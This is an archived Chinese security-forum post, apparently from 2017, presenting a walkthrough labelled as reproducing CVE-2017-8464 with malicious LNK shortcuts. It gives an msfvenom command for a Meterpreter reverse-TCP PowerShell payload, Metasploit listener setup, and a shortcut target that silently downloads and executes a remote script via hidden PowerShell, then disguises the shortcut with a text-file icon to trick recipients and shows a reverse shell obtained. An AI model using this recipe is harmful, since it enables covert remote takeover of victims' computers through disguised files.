@@ -1,0 +1,196 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>CVE-2017-8464 lnk快捷方式复现小技巧</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>CVE-2017-8464 lnk快捷方式复现小技巧</h1>
+
+<div class="meta">
+
+作者：白色小黑
+
+<br>
+
+发布时间：2017-06-16 11:13:13
+
+<br>
+
+浏览：4563
+
+&nbsp;&nbsp;
+
+评论：22
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">CVE-2017-8464 lnk快捷方式复现小技巧</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2017-06-16 11:13:13</span>
+<span class="meta_comments"><a href="articles-40477.html#comments">22</a></span>
+                        <span class="meta_author"><a href="members-profile-11113.html" title="白色小黑" rel="author" class="article-meta-data"><i class="fa fa-user"></i>白色小黑</a></span>
+                        <span class="meta_eyes">4563</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><strong>0X00</strong><br>
+<br>
+其实这些东西也没什么好稀奇的，很多大牛都已经事先复现成功了，但是我也想来造一个轮子！<img src="images/smilies/default/bq66.gif" smilieid="437" border="0" alt=""> <br>
+<br>
+<strong>0X01</strong><br>
+<br>
+主要就是在复现的基础上加上一些以前自己玩badusb的小技巧<br>
+<br>
+<strong>0X02</strong><br>
+<br>
+我们首先用MSF生成一个payload：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/1706161038cb6dd023d9c01840.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/1706161038cb6dd023d9c01840.png" class="size-full visible animated" width="480px"></a></div><div id="code0"><pre><code>msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=你的IP LPORT=端口 -f psh-reflection &gt;ww.ps1</code></pre></div>（我这边是用的外网的kali所以在Xshell里面执行的）<br>
+<br>
+现在用sz ww.ps1命令把生成的payload下载到本机电脑<br>
+<br>
+然后将ww.ps1上传到你自己的web目录下！<br>
+<br>
+这边设置msf监听payload<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/170616105183665ff28f4da51f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/170616105183665ff28f4da51f.png" class="size-full visible animated" width="480px"></a></div><div id="code1"><pre><code>1：use exploit/multi/handler&nbsp;&nbsp;（执行MSF的监听模块）<br>
+<br>
+2：set payload windows/meterpreter/reverse_tcp&nbsp;&nbsp;（设置监听payload）<br>
+<br>
+3： set LHOST IP<br>
+<br>
+4：set LPORT 端口<br>
+<br>
+5：set exitonsession false&nbsp;&nbsp;（开启后台监听）<br>
+<br>
+6：exploit -j&nbsp;&nbsp;（开始监听）</code></pre></div><strong>0X02</strong><br>
+<br>
+这边我们就来制作我们的lnk后门程序了！<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/1706161058a814ea004e7be9b9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/1706161058a814ea004e7be9b9.png" class="size-full visible animated" width="480px"></a></div><div id="code2"><pre><code>cmd.exe /c start /min powershell -w hidden ""IEX (New-Object Net.WebClient).DownloadString('http://www.xxxx.com/ww.ps1'); ""</code></pre></div>这段代码的意思是以cmd执行powershell远程下载并执行我web目录下的ww.ps1文件！其中/c start /min powershell -w hidden主要作用就是为了隐藏powershell那个蓝色的框<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/17061611029cb7760aaaab16e2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/17061611029cb7760aaaab16e2.png" class="size-full visible animated" width="292px"></a></div><br>
+<br>
+这样的东西你发给谁他都不会打开的！<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/17061611049fc209754a4abebc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/17061611049fc209754a4abebc.png" class="size-full visible animated" width="449px"></a></div><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/170616110564fc5082d621736f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/170616110564fc5082d621736f.png" class="size-full visible animated" width="392px"></a></div><br>
+<br>
+在这里你随便输入个字母然后回车就会出现很多图标给你更换<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/1706161107e53eca53f09e3457.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/1706161107e53eca53f09e3457.png" class="size-full visible animated" width="350px"></a></div><br>
+<br>
+我们换个系统文本的图标<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/1706161108a7c5005326c81024.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/1706161108a7c5005326c81024.png" class="size-full visible animated" width="160px"></a></div><br>
+<br>
+然后我们双击运行<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/170616111005bf013b6ea49971.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/170616111005bf013b6ea49971.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+这边已经成功反弹回来了<br>
+<br>
+<strong>0X04</strong><br>
+<br>
+只是造个轮子，很多地方还比不上大佬些，各种奇淫技巧还需要大佬们支招！<img src="images/smilies/default/bq49.gif" smilieid="418" border="0" alt=""> <br>
+<br>
+自评TCV 0</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-11113.html"><span>白色小黑</span></a><span class="posts">9篇文章</span><span class="posts">150篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">白色的菜鸟小黑一枚！</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
